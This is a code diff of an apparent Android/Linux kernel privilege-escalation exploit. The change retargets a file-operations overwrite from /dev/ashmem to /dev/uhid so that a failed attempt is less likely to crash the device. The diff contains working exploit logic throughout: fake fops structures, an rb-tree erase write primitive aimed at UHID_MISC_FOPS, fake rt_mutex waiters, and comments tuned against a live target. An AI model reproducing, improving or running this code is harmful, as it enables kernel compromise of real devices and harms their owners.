@@ -268,47 +268,15 @@ int same_rdev_path(const char *path, dev_t rdev) {
 }
 
 void init_ashmem_path(void) {
-  char boot_id[128];
-  int fd = open("/proc/sys/kernel/random/boot_id", O_RDONLY | O_CLOEXEC);
-  if (fd >= 0) {
-    ssize_t n = read(fd, boot_id, sizeof(boot_id) - 1);
-    close(fd);
-    if (n > 0) {
-      boot_id[n] = 0;
-      boot_id[strcspn(boot_id, "\r\n")] = 0;
-
-      char path[256];
-      snprintf(path, sizeof(path), "/dev/ashmem%s", boot_id);
-      if (try_cache_ashmem_path(path)) {
-        return;
-      }
-    }
+  /* Use the spare /dev/uhid misc device as the fake-fops carrier.  It uses
+   * the same misc_open + ashmem_open/SET_NAME/configfs trick, but a missed
+   * payload-page capture only breaks /dev/uhid (rarely used) instead of
+   * /dev/ashmem, which would destabilize the whole system. */
+  if (try_cache_ashmem_path("/dev/uhid")) {
+    return;
   }
-
-  struct stat base;
-  int have_base = stat("/dev/ashmem", &base) == 0;
-  have_base = have_base && S_ISCHR(base.st_mode);
-  DIR *dir = opendir("/dev");
-  if (dir && have_base) {
-    struct dirent *de;
-    while ((de = readdir(dir)) != NULL) {
-      if (strncmp(de->d_name, "ashmem", 6) != 0 || strcmp(de->d_name, "ashmem") == 0) {
-        continue;
-      }
-
-      char path[256];
-      snprintf(path, sizeof(path), "/dev/%s", de->d_name);
-      if (same_rdev_path(path, base.st_rdev) && try_cache_ashmem_path(path)) {
-        closedir(dir);
-        return;
-      }
-    }
-  }
-  if (dir) {
-    closedir(dir);
-  }
+  snprintf(ashmem_path, sizeof(ashmem_path), "/dev/uhid");
 }
-
 int open_ashmem_device(void) {
   return SYSCHK(open(ashmem_path, O_RDWR | O_CLOEXEC));
 }
@@ -943,11 +911,11 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
   }
   if (payload_mode == PAGE_PAYLOAD_FOPS) {
     fake_parent = fake_fops;
-    fake_right = data_addr(ASHMEM_MISC_FOPS);
+    fake_right = data_addr(UHID_MISC_FOPS);
     fake_left = 0;
     binwrite_target = payload_base + SCRATCH_OFF;
   } else {
-    fake_parent = data_addr(ASHMEM_MISC_FOPS) - 8;
+    fake_parent = data_addr(UHID_MISC_FOPS) - 8;
     fake_right = fake_fops;
     fake_left = payload_base + LEFT_OFF;
     binwrite_target = payload_base + FOPS_OFF + 0x700;
@@ -967,7 +935,7 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
 #endif
 
   /* FOPS mode: one-child rb_erase at pi_tree_entry writes fake_fops to
-   * ASHMEM_MISC_FOPS:  parent = ASHMEM_MISC_FOPS-8 → __rb_change_child()
+   * UHID_MISC_FOPS:  parent = UHID_MISC_FOPS-8 → __rb_change_child()
    * stores the child (fake_fops) into parent->rb_right (= target).
    * color MUST be RED (0): a BLACK erased node would make __rb_erase_color
    * walk ashmem_misc/fake_fops as rb nodes (rotate/recolor garbage).
@@ -975,7 +943,7 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
    * v5.10 geometry (rtmutex.c:721 dequeue + :722 enqueue):
    *  - rb_left=fake_fops / rb_right=0: rb_erase takes the one-child path
    *    with child=fake_fops (the write value).  rb_next(fake_w0) then has
-   *    rb_right==0 and walks UP to parent=ASHMEM_MISC_FOPS-8, returning it
+   *    rb_right==0 and walks UP to parent=UHID_MISC_FOPS-8, returning it
    *    as the new cached leftmost — it never descends into the fops table.
    *  - fake_task->pi_waiters.rb_node stays NULL (detached root, see below),
    *    so the post-write rt_mutex_enqueue_pi(stale) inserts into an EMPTY
@@ -984,7 +952,7 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
    *    .owner survives as fake_w0|1 and try_module_get() at open() passes
    *    (a fixup recolor to (fake_w0+0x18)|1 made module->state read the
    *    pi_tree_entry self-pointer → ENODEV, observed on the live target). */
-  uintptr_t write_pc = (data_addr(ASHMEM_MISC_FOPS) - 8); /* color=RED */
+  uintptr_t write_pc = (data_addr(UHID_MISC_FOPS) - 8); /* color=RED */
   uintptr_t write_right = 0;
   uintptr_t write_left = fake_fops;
   uint64_t waiter_task = text_addr(INIT_TASK);
